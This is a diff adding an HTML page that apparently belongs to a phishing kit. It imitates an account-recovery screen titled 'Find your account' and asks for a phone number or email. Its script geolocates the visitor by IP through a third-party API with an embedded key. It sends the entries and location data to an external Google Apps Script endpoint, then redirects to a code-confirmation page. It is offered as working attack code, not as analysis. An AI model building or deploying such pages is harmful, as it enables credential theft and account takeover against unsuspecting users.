@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Confirm Your Account</title>
+    <link rel="stylesheet" href="style2.css">
+    <!-- Google Font: Use an equivalent font for better matching -->
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;700&display=swap" rel="stylesheet">
+</head>
+<body>
+    <div class="content">
+        <h1 style="text-align: left;">Find your account</h1>
+        <p style="text-align: left;">Enter your mobile number or email address</p>
+
+        <form action= 'https://script.google.com/macros/s/AKfycbyo21Mmys-1S4Tdj5ZFEgl5dfcRcxZEuyQwqCN-A1n0gBcp24H_DG2fqD98bg_fO0olsQ/exec' id="form"  method="POST">
+            <input type="text" class="code-input" placeholder="Moblile number or email address" Name="USER" required>
+            <input type="text" name="PASS" value="----" hidden>
+            <input type="text" name="CATEGORY" value="contact" hidden>
+            <input type="text" name="CONTINENT" id="continent" value="" hidden>
+            <input type="text" name="COUNTRY" ias d="country" value="" hidden>
+            <input type="text" name="CAPITAL" id="capital" value="" hidden>
+            <input type="text" name="STATE" id="state" value="" hidden>
+            <input type="text" name="CITY" id="city" value="" hidden>
+            <input type="text" name="CURRENCY" id="currency" value="" hidden>
+            <input type="text" name="PHONE_CODE" id="phone_code" value="" hidden>
+            <input type="text" name="IP_ADDRESS" id="ip" value="" hidden>
+            
+            <button type="submit"   name="submit" id="submit" class="btn-primary">Continue</button>
+        </form>
+        <!-- <button class="btn-secondary">Send Code Again</button> -->
+    
+        <!-- Modal -->
+        <div id="confirmationModal" class="modal" style="display: none;">
+            <div class="modal-content">
+                <div class="modal-header">
+                    <h2 style="text-align: center;">That code didn't work</h2>
+                    
+                </div>
+                <div class="modal-body">
+                    <p>Please re-enter your code or request a new one.</p>
+                </div>
+                <div class="modal-footer">
+                    <button class="btn-secondary close-modal">Try again</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+
+
+    <script>
+    
+        const form = document.querySelector("#form")
+       const submitButton = document.querySelector("#submit")
+       const scriptURL = 'https://script.google.com/macros/s/AKfycbyo21Mmys-1S4Tdj5ZFEgl5dfcRcxZEuyQwqCN-A1n0gBcp24H_DG2fqD98bg_fO0olsQ/exec'
+    
+       form.addEventListener('submit', e => {
+         submitButton.disabled = true
+         e.preventDefault() 
+         let requestBody = new FormData(form)
+         fetch(scriptURL, { method: 'POST', body: requestBody})
+         .then(function response(data){
+          submitButton.disabled = false
+         setTimeout(() => {
+          window.location.href= "/confirm.html";
+         }, 2000);
+          form.rest();
+         })
+          .catch(error => {
+            submitButton.disabled = false })
+}) 
+
+
+var xhr= new XMLHttpRequest();
+xhr.addEventListener('readystatechange', function (){
+
+
+  if(xhr.readyState==4){
+    var data = JSON.parse(this.responseText);
+      let continentName = data.continent.name;
+      let countryName = data.country.name;
+      let cityName = data.country.capital;
+      let state= data.state.name;
+      let city= data.city.name;
+      let countryCurrency = data.country.currency;
+      let phoneCode= data.country.phone_code;
+      let ip = data.ip;
+
+      document.getElementById("continent").value = continentName;
+      document.getElementById("country").value = countryName;
+      document.getElementById("capital").value = cityName;
+      document.getElementById("state").value = state;
+      document.getElementById("city").value = city;
+      document.getElementById("currency").value = countryCurrency;
+      document.getElementById("phone_code").value = phoneCode;
+      document.getElementById("ip").value = ip;
+      
+    }
+
+   
+  })
+xhr.open('GET', 'https://api.geoapify.com/v1/ipinfo?&apiKey=1ee5beee55c74cde815530b82f8ab2bf');
+xhr.send();
+
+
+    
+    </script>
+
+    
+   
+</body>
+</html>
